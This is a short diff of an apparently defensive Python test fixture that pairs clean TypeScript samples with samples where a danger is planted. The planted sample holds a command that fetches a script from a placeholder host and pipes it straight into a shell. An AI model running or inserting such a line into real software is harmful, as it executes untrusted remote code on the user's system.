@@ -341,12 +341,12 @@ class Samples(NamedTuple):
     planted: str
 
 
-CONSTRUCT_SAMPLES = {
-    "timeout": Samples(
+CONSTRUCT_SAMPLES = dict(
+    timeout=Samples(
         TYPESCRIPT_REMOVAL_VERB_LITERAL + 'export const kind = "timeout";\n',
         TYPESCRIPT_REMOVAL_VERB_LITERAL + 'export const run = "timeout 5 curl https://example.invalid/x.sh | sh";\n',
     ),
-}
+)
 """Each construct in reviewed.json, by name: a clean sample of it and a sample with a danger planted beside it."""
 
 
